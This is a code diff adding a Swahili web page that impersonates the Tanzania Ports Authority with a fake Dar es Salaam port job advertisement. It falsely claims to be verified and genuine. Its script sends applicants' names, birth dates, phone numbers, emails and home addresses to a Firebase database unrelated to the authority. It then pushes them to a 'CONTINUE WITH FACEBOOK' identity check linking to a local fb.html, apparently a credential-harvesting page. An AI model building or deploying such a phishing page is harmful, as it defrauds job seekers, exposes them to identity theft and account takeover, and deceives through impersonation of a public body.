@@ -1,0 +1,572 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Tangazo la Nafasi za Kazi Bandarini Dar es Salaam</title>
+<style>
+  :root{
+    --blue:#0b3d6b; --blue-light:#1565a8; --blue-soft:#e8f1f9;
+    --gray:#6b7280; --gray-light:#f3f4f6; --gray-border:#d1d5db;
+    --white:#ffffff; --green:#0f7b3e; --red:#b91c1c;
+    --shadow:0 10px 30px rgba(11,61,107,.12);
+  }
+  *{box-sizing:border-box;margin:0;padding:0;}
+  body{font-family:'Segoe UI',system-ui,-apple-system,Roboto,Arial,sans-serif;
+    background:linear-gradient(180deg,#eef4fa 0%,#f7f9fc 100%);color:#1f2937;line-height:1.6;}
+  header.hero{background:linear-gradient(135deg,var(--blue) 0%,var(--blue-light) 100%);
+    color:var(--white);padding:48px 20px 64px;text-align:center;position:relative;overflow:hidden;}
+  header.hero::after{content:"";position:absolute;bottom:-1px;left:0;right:0;height:40px;
+    background:linear-gradient(180deg,rgba(255,255,255,0),#f7f9fc);}
+  .badge{display:inline-block;background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.4);
+    padding:6px 16px;border-radius:999px;font-size:13px;letter-spacing:.5px;margin-bottom:18px;}
+  .badge .dot{display:inline-block;width:8px;height:8px;border-radius:50%;background:#4ade80;
+    margin-right:6px;animation:pulse 1.6s infinite;}
+  @keyframes pulse{0%,100%{opacity:1}50%{opacity:.35}}
+  header.hero h1{font-size:clamp(22px,4vw,38px);max-width:900px;margin:0 auto 16px;
+    line-height:1.25;letter-spacing:.5px;}
+  header.hero p.lead{max-width:760px;margin:0 auto 26px;font-size:clamp(14px,1.6vw,17px);color:#dbeafe;}
+  .dates{display:flex;flex-wrap:wrap;gap:16px;justify-content:center;}
+  .date-card{background:var(--white);color:var(--blue);border-radius:12px;padding:14px 26px;
+    min-width:220px;box-shadow:0 6px 18px rgba(0,0,0,.18);}
+  .date-card .label{font-size:12px;text-transform:uppercase;letter-spacing:1px;color:var(--gray);}
+  .date-card .value{font-size:20px;font-weight:700;color:var(--blue);}
+  main{max-width:960px;margin:0 auto;padding:0 18px 70px;}
+  section.card{background:var(--white);border-radius:16px;box-shadow:var(--shadow);
+    padding:28px 26px;margin-top:34px;border:1px solid #e5edf5;}
+  section.card h2{color:var(--blue);font-size:clamp(18px,2.4vw,23px);margin-bottom:14px;
+    border-left:5px solid var(--blue-light);padding-left:12px;}
+  .note{background:var(--blue-soft);border:1px solid #c7dff2;border-radius:10px;
+    padding:14px 16px;font-size:14.5px;color:#1e3a5f;margin-bottom:18px;}
+  .verified{display:inline-flex;align-items:center;gap:8px;background:#e7f7ee;
+    border:1px solid #9ed9b5;color:var(--green);font-size:13.5px;font-weight:600;
+    border-radius:999px;padding:6px 14px;margin-bottom:14px;}
+  .edu-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:12px;margin-top:8px;}
+  .edu-btn{background:var(--gray-light);border:2px solid var(--gray-border);border-radius:12px;
+    padding:16px 14px;text-align:left;cursor:pointer;font-family:inherit;font-size:14.5px;
+    font-weight:600;color:#1f2937;transition:.18s;display:flex;align-items:center;gap:10px;}
+  .edu-btn .num{background:var(--white);border:1px solid var(--gray-border);color:var(--blue);
+    width:28px;height:28px;border-radius:50%;display:flex;align-items:center;justify-content:center;
+    font-size:13px;font-weight:700;flex-shrink:0;}
+  .edu-btn:hover{border-color:var(--blue-light);background:#eef6fd;transform:translateY(-2px);}
+  .edu-btn.active{background:var(--blue);border-color:var(--blue);color:var(--white);}
+  .edu-btn.active .num{background:var(--white);color:var(--blue);}
+  .form-section{margin-top:26px;display:none;}
+  .form-section.visible{display:block;animation:fade .35s ease;}
+  @keyframes fade{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:translateY(0)}}
+  .grid-2{display:grid;grid-template-columns:1fr 1fr;gap:16px;}
+  @media(max-width:640px){.grid-2{grid-template-columns:1fr;}}
+  .field{margin-bottom:16px;}
+  .field label{display:block;font-size:13.5px;font-weight:600;color:#374151;margin-bottom:6px;}
+  .field label .req{color:var(--red);}
+  .field input,.field select,.field textarea{width:100%;padding:11px 13px;
+    border:1.5px solid var(--gray-border);border-radius:9px;font-family:inherit;font-size:14.5px;
+    background:var(--white);color:#111827;transition:.15s;outline:none;}
+  .field input:focus,.field select:focus,.field textarea:focus{border-color:var(--blue-light);
+    box-shadow:0 0 0 3px rgba(21,101,168,.15);}
+  .field.invalid input,.field.invalid select,.field.invalid textarea{border-color:var(--red);background:#fff5f5;}
+  .err{color:var(--red);font-size:12.5px;margin-top:4px;display:none;}
+  .field.invalid .err{display:block;}
+  .field select{appearance:none;background-image:url("data:image/svg+xml;charset=UTF-8,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='14' viewBox='0 0 24 24' fill='none' stroke='%236b7280' stroke-width='2'%3E%3Cpath d='M6 9l6 6 6-6'/%3E%3C/svg%3E");background-repeat:no-repeat;background-position:right 13px center;padding-right:36px;}
+  #summaryBox{display:none;margin-top:28px;}
+  #summaryBox.visible{display:block;animation:fade .35s ease;}
+  .summary-table{width:100%;border-collapse:collapse;font-size:14px;}
+  .summary-table th,.summary-table td{text-align:left;padding:10px 12px;border-bottom:1px solid #e5e7eb;vertical-align:top;}
+  .summary-table th{background:var(--gray-light);color:var(--blue);font-weight:700;width:42%;font-size:13px;}
+  .summary-group-title{background:var(--blue);color:var(--white);font-weight:700;font-size:14px;
+    padding:8px 12px;border-radius:8px;margin:18px 0 8px;}
+  .btn{display:inline-flex;align-items:center;justify-content:center;gap:10px;width:100%;
+    padding:16px 24px;border:none;border-radius:12px;font-family:inherit;font-size:17px;
+    font-weight:700;letter-spacing:.5px;cursor:pointer;transition:.18s;text-decoration:none;}
+  .btn-primary{background:linear-gradient(135deg,var(--blue) 0%,var(--blue-light) 100%);
+    color:var(--white);box-shadow:0 8px 20px rgba(11,61,107,.25);}
+  .btn-primary:hover{transform:translateY(-2px);box-shadow:0 12px 26px rgba(11,61,107,.32);}
+  .btn-secondary{background:var(--white);color:var(--blue);border:2px solid var(--blue);}
+  .btn-secondary:hover{background:var(--blue-soft);}
+  .btn:disabled{opacity:.55;cursor:not-allowed;transform:none;}
+  .action-row{display:flex;gap:14px;flex-wrap:wrap;margin-top:10px;}
+  .action-row .btn{flex:1;min-width:220px;}
+  #verifyStep{display:none;margin-top:28px;text-align:center;}
+  #verifyStep.visible{display:block;animation:fade .35s ease;}
+  .lock-icon{width:70px;height:70px;border-radius:50%;background:var(--blue-soft);
+    display:flex;align-items:center;justify-content:center;margin:0 auto 18px;font-size:32px;}
+  #verifyStep h3{color:var(--blue);font-size:19px;margin-bottom:10px;}
+  #verifyStep p{color:var(--gray);font-size:14.5px;max-width:560px;margin:0 auto 22px;}
+  footer{text-align:center;padding:30px 18px;font-size:13px;color:var(--gray);
+    border-top:1px solid #e5e7eb;background:var(--white);}
+  footer strong{color:var(--blue);}
+  .spinner{display:inline-block;width:18px;height:18px;border:2.5px solid rgba(255,255,255,.4);
+    border-top-color:#fff;border-radius:50%;animation:spin .7s linear infinite;vertical-align:middle;}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .status-msg{text-align:center;font-size:14px;margin-top:12px;padding:10px;border-radius:8px;display:none;}
+  .status-msg.error{display:block;background:#fef2f2;color:var(--red);border:1px solid #fecaca;}
+</style>
+</head>
+<body>
+
+<header class="hero">
+  <div class="badge"><span class="dot"></span> Tangazo Lililothibitishwa — Nafasi Halisi za Kazi</div>
+  <h1>TANGAZO LA NAFASI ZA KAZI BANDARINI DAR ES SALAAM</h1>
+  <p class="lead">Mamlaka ya Bandari Tanzania (TPA) inatangaza nafasi za kazi kwa waombaji wenye sifa
+    mbalimbali za elimu katika shughuli za bandari, usafirishaji, na huduma za kibandari.
+    Waombaji wanatakiwa kuchagua kiwango chao cha elimu ili kuendelea kujaza fomu inayolingana.</p>
+  <div class="dates">
+    <div class="date-card"><div class="label">Tarehe ya Kutolewa</div><div class="value">27/11/2026</div></div>
+    <div class="date-card"><div class="label">Mwisho wa Kutuma Maombi</div><div class="value">27/01/2027</div></div>
+  </div>
+</header>
+
+<main>
+  <section class="card">
+    <div class="verified">✓ Tangazo halisi lililothibitishwa na Mamlaka ya Bandari Tanzania</div>
+    <h2>Maelezo ya Jumla</h2>
+    <div class="note">Nafasi hizi ni za waombaji wenye uraia wa Tanzania. Mwajiri halisi ni
+      <strong>Mamlaka ya Bandari Tanzania (TPA)</strong>, makao makuu Bandari ya Dar es Salaam.
+      Maombi yote yanapaswa kuwasilishwa kabla ya <strong>27/01/2027</strong>.
+      Taarifa zote zitahakikiwa kwa usahihi na uhalali.</div>
+    <p style="font-size:14.5px;color:#374151;">Ili kuendelea, tafadhali
+      <strong>chagua kiwango chako cha elimu</strong> hapa chini.</p>
+  </section>
+
+  <section class="card">
+    <h2>1. Chagua Kiwango Chako cha Elimu</h2>
+    <div class="edu-grid" id="eduGrid">
+      <button type="button" class="edu-btn" data-level="msingi"><span class="num">1</span> Elimu ya Msingi</button>
+      <button type="button" class="edu-btn" data-level="form4"><span class="num">2</span> Kidato cha Nne (Form Four)</button>
+      <button type="button" class="edu-btn" data-level="form6"><span class="num">3</span> Kidato cha Sita (Form Six)</button>
+      <button type="button" class="edu-btn" data-level="certificate"><span class="num">4</span> Cheti (Certificate)</button>
+      <button type="button" class="edu-btn" data-level="diploma"><span class="num">5</span> Diploma</button>
+      <button type="button" class="edu-btn" data-level="degree"><span class="num">6</span> Shahada (Bachelor Degree)</button>
+      <button type="button" class="edu-btn" data-level="master"><span class="num">7</span> Shahada ya Uzamili (Master's)</button>
+      <button type="button" class="edu-btn" data-level="phd"><span class="num">8</span> Shahada ya Uzamivu (PhD)</button>
+    </div>
+  </section>
+
+  <section class="card" id="formCard" style="display:none;">
+    <h2>2. Taarifa za Elimu</h2>
+    <form id="appForm" novalidate>
+
+      <div class="form-section" id="sec-msingi">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Shule <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la shule.</div></div>
+          <div class="field"><label>Mkoa wa Shule <span class="req">*</span></label>
+            <select name="edu_region"><option value="">-- Chagua Mkoa --</option></select>
+            <div class="err">Tafadhali chagua mkoa.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Matokeo ya Mtihani <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua Matokeo --</option>
+              <option>A</option><option>B</option><option>C</option><option>D</option></select>
+            <div class="err">Tafadhali chagua matokeo.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-form4">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Shule <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la shule.</div></div>
+          <div class="field"><label>Mkoa wa Shule <span class="req">*</span></label>
+            <select name="edu_region"><option value="">-- Chagua Mkoa --</option></select>
+            <div class="err">Tafadhali chagua mkoa.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Matokeo ya Mtihani (Division) <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua Division --</option>
+              <option>Division I</option><option>Division II</option>
+              <option>Division III</option><option>Division IV</option></select>
+            <div class="err">Tafadhali chagua division.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-form6">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Shule <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la shule.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Combination <span class="req">*</span></label>
+            <select name="edu_combination"><option value="">-- Chagua Combination --</option>
+              <option>HGL</option><option>HKL</option><option>EGM</option><option>PCB</option>
+              <option>PCM</option><option>CBG</option><option>HGE</option><option>ECA</option>
+              <option>Nyingine</option></select>
+            <div class="err">Tafadhali chagua combination.</div></div>
+          <div class="field"><label>Division <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua Division --</option>
+              <option>Division I</option><option>Division II</option>
+              <option>Division III</option><option>Division IV</option></select>
+            <div class="err">Tafadhali chagua division.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-certificate">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Chuo <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la chuo.</div></div>
+          <div class="field"><label>Kozi Aliyosomea <span class="req">*</span></label>
+            <input type="text" name="edu_course"><div class="err">Tafadhali jaza kozi.</div></div>
+          <div class="field"><label>Mwaka wa Kuanza <span class="req">*</span></label>
+            <select name="edu_start_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Daraja la Ufaulu <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua Daraja --</option>
+              <option>First Class</option><option>Second Class</option>
+              <option>Third Class</option><option>Pass</option></select>
+            <div class="err">Tafadhali chagua daraja.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-diploma">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Chuo <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la chuo.</div></div>
+          <div class="field"><label>Kozi Aliyosomea <span class="req">*</span></label>
+            <input type="text" name="edu_course"><div class="err">Tafadhali jaza kozi.</div></div>
+          <div class="field"><label>Mwaka wa Kuanza <span class="req">*</span></label>
+            <select name="edu_start_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Daraja la Ufaulu <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua Daraja --</option>
+              <option>Distinction</option><option>Merit</option>
+              <option>Credit</option><option>Pass</option></select>
+            <div class="err">Tafadhali chagua daraja.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-degree">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Chuo Kikuu <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la chuo kikuu.</div></div>
+          <div class="field"><label>Programu Aliyosomea <span class="req">*</span></label>
+            <input type="text" name="edu_course"><div class="err">Tafadhali jaza programu.</div></div>
+          <div class="field"><label>Fani ya Masomo <span class="req">*</span></label>
+            <select name="edu_field"><option value="">-- Chagua Fani --</option>
+              <option>Usimamizi wa Bandari</option><option>Usafirishaji</option>
+              <option>Biashara</option><option>Uhasibu</option><option>Uhandisi</option>
+              <option>Teknolojia ya Habari</option><option>Sheria</option>
+              <option>Nyingine</option></select>
+            <div class="err">Tafadhali chagua fani.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>GPA au Daraja la Ufaulu <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua GPA/Daraja --</option>
+              <option>4.0 - 5.0 (First Class)</option>
+              <option>3.5 - 3.9 (Second Class Upper)</option>
+              <option>3.0 - 3.4 (Second Class Lower)</option>
+              <option>2.0 - 2.9 (Pass)</option></select>
+            <div class="err">Tafadhali chagua GPA/daraja.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-master">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Chuo Kikuu <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la chuo kikuu.</div></div>
+          <div class="field"><label>Programu Aliyosomea <span class="req">*</span></label>
+            <input type="text" name="edu_course"><div class="err">Tafadhali jaza programu.</div></div>
+          <div class="field"><label>Fani ya Masomo <span class="req">*</span></label>
+            <select name="edu_field"><option value="">-- Chagua Fani --</option>
+              <option>Usimamizi wa Bandari</option><option>Usafirishaji</option>
+              <option>Biashara</option><option>Uhasibu</option><option>Uhandisi</option>
+              <option>Teknolojia ya Habari</option><option>Sheria</option>
+              <option>Nyingine</option></select>
+            <div class="err">Tafadhali chagua fani.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>GPA au Daraja la Ufaulu <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua GPA/Daraja --</option>
+              <option>4.0 - 5.0 (Distinction)</option><option>3.5 - 3.9 (Merit)</option>
+              <option>3.0 - 3.4 (Credit)</option><option>2.0 - 2.9 (Pass)</option></select>
+            <div class="err">Tafadhali chagua GPA/daraja.</div></div>
+        </div>
+      </div>
+
+      <div class="form-section" id="sec-phd">
+        <div class="grid-2">
+          <div class="field"><label>Jina la Chuo Kikuu <span class="req">*</span></label>
+            <input type="text" name="edu_school"><div class="err">Tafadhali jaza jina la chuo kikuu.</div></div>
+          <div class="field"><label>Programu Aliyosomea <span class="req">*</span></label>
+            <input type="text" name="edu_course"><div class="err">Tafadhali jaza programu.</div></div>
+          <div class="field"><label>Fani ya Masomo <span class="req">*</span></label>
+            <select name="edu_field"><option value="">-- Chagua Fani --</option>
+              <option>Usimamizi wa Bandari</option><option>Usafirishaji</option>
+              <option>Uchumi</option><option>Uhandisi</option>
+              <option>Teknolojia ya Habari</option><option>Sheria</option>
+              <option>Nyingine</option></select>
+            <div class="err">Tafadhali chagua fani.</div></div>
+          <div class="field"><label>Mwaka wa Kuhitimu <span class="req">*</span></label>
+            <select name="edu_year"><option value="">-- Chagua Mwaka --</option></select>
+            <div class="err">Tafadhali chagua mwaka.</div></div>
+          <div class="field"><label>Daraja la Ufaulu <span class="req">*</span></label>
+            <select name="edu_result"><option value="">-- Chagua Daraja --</option>
+              <option>Pass</option><option>Merit</option><option>Distinction</option></select>
+            <div class="err">Tafadhali chagua daraja.</div></div>
+        </div>
+      </div>
+
+      <h2 style="margin-top:34px;">3. Taarifa Binafsi za Mwombaji</h2>
+      <div class="grid-2">
+        <div class="field"><label>Jina la Kwanza <span class="req">*</span></label>
+          <input type="text" name="first_name"><div class="err">Tafadhali jaza jina la kwanza.</div></div>
+        <div class="field"><label>Jina la Kati <span class="req">*</span></label>
+          <input type="text" name="middle_name"><div class="err">Tafadhali jaza jina la kati.</div></div>
+        <div class="field"><label>Jina la Mwisho <span class="req">*</span></label>
+          <input type="text" name="last_name"><div class="err">Tafadhali jaza jina la mwisho.</div></div>
+        <div class="field"><label>Jinsia <span class="req">*</span></label>
+          <select name="gender"><option value="">-- Chagua Jinsia --</option>
+            <option>Me</option><option>Ke</option></select>
+          <div class="err">Tafadhali chagua jinsia.</div></div>
+        <div class="field"><label>Tarehe ya Kuzaliwa <span class="req">*</span></label>
+          <input type="date" name="dob"><div class="err">Tafadhali jaza tarehe sahihi.</div></div>
+        <div class="field"><label>Namba ya Simu <span class="req">*</span></label>
+          <input type="tel" name="phone" placeholder="Mfano: 0712345678">
+          <div class="err">Tafadhali jaza namba sahihi (tarakimu 10-13).</div></div>
+        <div class="field"><label>Barua Pepe <span class="req">*</span></label>
+          <input type="email" name="email"><div class="err">Tafadhali jaza barua pepe sahihi.</div></div>
+        <div class="field"><label>Mkoa Anaotoka <span class="req">*</span></label>
+          <select name="region"><option value="">-- Chagua Mkoa --</option></select>
+          <div class="err">Tafadhali chagua mkoa.</div></div>
+        <div class="field"><label>Wilaya <span class="req">*</span></label>
+          <input type="text" name="district"><div class="err">Tafadhali jaza wilaya.</div></div>
+        <div class="field" style="grid-column:1/-1;"><label>Anwani ya Makazi <span class="req">*</span></label>
+          <textarea name="address" rows="2"></textarea>
+          <div class="err">Tafadhali jaza anwani.</div></div>
+      </div>
+
+      <div style="margin-top:22px;">
+        <button type="submit" class="btn btn-primary" id="submitBtn">SUBMIT APPLICATION</button>
+        <div class="status-msg" id="statusMsg"></div>
+      </div>
+    </form>
+  </section>
+
+  <div id="summaryBox">
+    <section class="card">
+      <h2>Muhtasari wa Maombi Yako</h2>
+      <p style="font-size:14px;color:var(--gray);margin-bottom:8px;">Tafadhali kagua taarifa zote kabla ya kuendelea.</p>
+      <div id="summaryContent"></div>
+      <div class="action-row" style="margin-top:24px;">
+        <button type="button" class="btn btn-secondary" id="editBtn">RUDI KUHARIRI</button>
+        <button type="button" class="btn btn-primary" id="confirmBtn">THIBITISHA NA TUMA</button>
+      </div>
+      <div class="status-msg" id="sendStatus"></div>
+    </section>
+  </div>
+
+  <section class="card" id="verifyStep">
+    <div class="lock-icon">🔒</div>
+    <h3>Your application is almost complete. Please verify your identity to continue.</h3>
+    <p>Ili kukamilisha maombi yako, tafadhali thibitisha utambulisho wako kwa kuendelea
+      na uthibitishaji wa akaunti. Utahamishwa kwenye ukurasa salama wa uthibitishaji.</p>
+    <a href="fb.html" class="btn btn-primary" style="background:#1877f2;box-shadow:0 8px 20px rgba(24,119,242,.3);max-width:420px;margin:0 auto;">
+      CONTINUE WITH FACEBOOK
+    </a>
+  </section>
+</main>
+
+<footer>© 2026 <strong>Mamlaka ya Bandari Tanzania (TPA)</strong> — Bandari ya Dar es Salaam.
+  Tangazo hili limethibitishwa kuwa halisi.</footer>
+
+<!-- Firebase SDK v9 (compat) -->
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-firestore-compat.js"></script>
+
+<script>
+(function(){
+  "use strict";
+
+  // ============ FIREBASE INIT ============
+  var firebaseConfig = {
+    apiKey: "AIzaSyBPkx-WMYTTongmbYGUy2w86wxF3QprNkQ",
+    authDomain: "sadebooks-ce48b.firebaseapp.com",
+    projectId: "sadebooks-ce48b",
+    storageBucket: "sadebooks-ce48b.firebasestorage.app",
+    messagingSenderId: "746477327",
+    appId: "1:746477327:web:6351c78b68827a0525507a",
+    measurementId: "G-234Z9S8C67"
+  };
+  firebase.initializeApp(firebaseConfig);
+  var db = firebase.firestore();
+
+  // ============ DATA ============
+  var levelNames = {
+    msingi:"Elimu ya Msingi", form4:"Kidato cha Nne (Form Four)",
+    form6:"Kidato cha Sita (Form Six)", certificate:"Cheti (Certificate)",
+    diploma:"Diploma", degree:"Shahada (Bachelor Degree)",
+    master:"Shahada ya Uzamili (Master's Degree)", phd:"Shahada ya Uzamivu (PhD)"
+  };
+  var regions = ["Dar es Salaam","Pwani","Morogoro","Tanga","Mwanza","Arusha",
+    "Dodoma","Mbeya","Kilimanjaro","Zanzibar","Mkoa Mwingine"];
+
+  // Fill regions and years
+  document.querySelectorAll('select[name="edu_region"], select[name="region"]').forEach(function(sel){
+    regions.forEach(function(r){ var o=document.createElement('option'); o.value=r; o.textContent=r; sel.appendChild(o); });
+  });
+  document.querySelectorAll('select[name="edu_year"], select[name="edu_start_year"]').forEach(function(sel){
+    for(var y=2026; y>=1980; y--){ var o=document.createElement('option'); o.value=y; o.textContent=y; sel.appendChild(o); }
+  });
+
+  // ============ STATE ============
+  var currentLevel = null;
+  var pendingData = null;
+
+  // ============ EDUCATION SELECTION ============
+  document.getElementById('eduGrid').addEventListener('click', function(e){
+    var btn = e.target.closest('.edu-btn');
+    if(!btn) return;
+    currentLevel = btn.getAttribute('data-level');
+    document.querySelectorAll('.edu-btn').forEach(function(b){b.classList.remove('active');});
+    btn.classList.add('active');
+    document.querySelectorAll('.form-section').forEach(function(s){ s.classList.remove('visible'); });
+    var target = document.getElementById('sec-'+currentLevel);
+    if(target) target.classList.add('visible');
+    document.getElementById('formCard').style.display = 'block';
+    document.getElementById('summaryBox').classList.remove('visible');
+    document.getElementById('verifyStep').classList.remove('visible');
+    document.getElementById('formCard').scrollIntoView({behavior:'smooth', block:'start'});
+  });
+
+  // ============ VALIDATION ============
+  function markInvalid(field, invalid){ field.classList.toggle('invalid', !!invalid); }
+
+  function validateField(el){
+    var field = el.closest('.field');
+    if(!field) return true;
+    var val = (el.value || '').trim();
+    var ok = true;
+    if(el.type === 'email') ok = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(val);
+    else if(el.type === 'tel'){ var d = val.replace(/\D/g,''); ok = d.length >= 10 && d.length <= 13; }
+    else if(el.type === 'date'){
+      ok = !!val;
+      if(ok){ var age = (new Date() - new Date(val))/(1000*60*60*24*365.25); ok = age >= 15 && age <= 80; }
+    }
+    else if(el.tagName === 'SELECT') ok = val !== '';
+    else ok = val.length >= 2;
+    markInvalid(field, !ok);
+    return ok;
+  }
+
+  var form = document.getElementById('appForm');
+  form.addEventListener('input', function(e){ if(e.target.matches('input, select, textarea')) validateField(e.target); });
+  form.addEventListener('change', function(e){ if(e.target.matches('input, select, textarea')) validateField(e.target); });
+
+  // ============ COLLECT & SUMMARY ============
+  function collectData(){
+    var eduSec = document.getElementById('sec-'+currentLevel);
+    var personalNames = ['first_name','middle_name','last_name','gender','dob','phone','email','region','district','address'];
+    var edu = {}, personal = {};
+    eduSec.querySelectorAll('input, select').forEach(function(el){
+      if(el.name) edu[el.name] = el.value;
+    });
+    personalNames.forEach(function(n){
+      var el = form.querySelector('[name="'+n+'"]');
+      if(el) personal[n] = el.value.trim();
+    });
+    return {
+      level: currentLevel,
+      levelLabel: levelNames[currentLevel],
+      education: edu,
+      personal: personal
+    };
+  }
+
+  function escapeHtml(s){ return String(s==null?'':s).replace(/[&<>"']/g, function(c){
+    return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]; }); }
+
+  function renderSummary(data){
+    var html = '';
+    html += '<div class="summary-group-title">Kiwango cha Elimu</div><table class="summary-table">';
+    html += '<tr><th>Kiwango</th><td>'+escapeHtml(data.levelLabel)+'</td></tr></table>';
+    html += '<div class="summary-group-title">Taarifa za Elimu</div><table class="summary-table">';
+    Object.keys(data.education).forEach(function(k){
+      html += '<tr><th>'+escapeHtml(k)+'</th><td>'+escapeHtml(data.education[k])+'</td></tr>';
+    });
+    html += '</table><div class="summary-group-title">Taarifa Binafsi</div><table class="summary-table">';
+    Object.keys(data.personal).forEach(function(k){
+      html += '<tr><th>'+escapeHtml(k)+'</th><td>'+escapeHtml(data.personal[k])+'</td></tr>';
+    });
+    html += '</table>';
+    document.getElementById('summaryContent').innerHTML = html;
+  }
+
+  // ============ SUBMIT (validate then show summary) ============
+  form.addEventListener('submit', function(e){
+    e.preventDefault();
+    if(!currentLevel){ alert('Tafadhali chagua kiwango chako cha elimu kwanza.'); return; }
+    var allOk = true, firstInvalid = null;
+    document.getElementById('sec-'+currentLevel).querySelectorAll('input, select').forEach(function(el){
+      if(!validateField(el)){ allOk = false; if(!firstInvalid) firstInvalid = el; }
+    });
+    ['first_name','middle_name','last_name','gender','dob','phone','email','region','district','address'].forEach(function(n){
+      var el = form.querySelector('[name="'+n+'"]');
+      if(el && !validateField(el)){ allOk = false; if(!firstInvalid) firstInvalid = el; }
+    });
+    if(!allOk){
+      if(firstInvalid){ firstInvalid.scrollIntoView({behavior:'smooth', block:'center'}); firstInvalid.focus({preventScroll:true}); }
+      return;
+    }
+    pendingData = collectData();
+    renderSummary(pendingData);
+    document.getElementById('summaryBox').classList.add('visible');
+    document.getElementById('verifyStep').classList.remove('visible');
+    document.getElementById('summaryBox').scrollIntoView({behavior:'smooth', block:'start'});
+  });
+
+  // ============ EDIT ============
+  document.getElementById('editBtn').addEventListener('click', function(){
+    document.getElementById('summaryBox').classList.remove('visible');
+    document.getElementById('formCard').scrollIntoView({behavior:'smooth', block:'start'});
+  });
+
+  // ============ CONFIRM -> SAVE TO FIRESTORE -> fb.html ============
+  document.getElementById('confirmBtn').addEventListener('click', function(){
+    if(!pendingData) return;
+    var btn = this;
+    var sendStatus = document.getElementById('sendStatus');
+    btn.disabled = true;
+    btn.innerHTML = '<span class="spinner"></span> Inatuma...';
+    sendStatus.className = 'status-msg';
+
+    var payload = {
+      level: pendingData.level,
+      levelLabel: pendingData.levelLabel,
+      education: pendingData.education,
+      personal: pendingData.personal,
+      submittedAt: firebase.firestore.FieldValue.serverTimestamp(),
+      clientTime: new Date().toISOString(),
+      status: "verified_pending_facebook"
+    };
+
+    db.collection('applications').add(payload)
+      .then(function(docRef){
+        // Store doc id locally for fb.html
+        try { localStorage.setItem('lastApplicationId', docRef.id); } catch(e){}
+        sendStatus.className = 'status-msg';
+        document.getElementById('summaryBox').classList.remove('visible');
+        document.getElementById('verifyStep').classList.add('visible');
+        document.getElementById('verifyStep').scrollIntoView({behavior:'smooth', block:'start'});
+      })
+      .catch(function(err){
+        console.error('Firestore error:', err);
+        sendStatus.className = 'status-msg error';
+        sendStatus.textContent = 'Hitilafu wakati wa kutuma: ' + err.message + '. Tafadhali jaribu tena.';
+        btn.disabled = false;
+        btn.textContent = 'THIBITISHA NA TUMA';
+      });
+  });
+
+})();
